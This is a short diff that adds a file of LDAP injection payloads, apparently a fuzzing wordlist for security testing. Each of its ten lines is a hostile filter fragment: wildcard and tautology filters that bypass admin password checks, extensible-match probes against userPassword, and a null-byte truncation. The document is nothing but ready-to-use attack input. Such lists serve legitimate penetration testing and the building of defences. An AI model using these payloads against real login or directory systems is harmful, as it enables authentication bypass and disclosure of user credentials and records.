@@ -1,0 +1,10 @@
+*(|(objectclass=*))
+*)(uid=*))(|(uid=*
+admin*)((|userpassword=*)
+(&(uid=admin)(!(&(1=0)(userPassword=q))))
+*)(|(cn=*
+admin)(&)
+userPassword:2.5.13.18:=123
+cn:dn:2.5.13.5:=John
+*))%00
+)(|(objectClass=*)
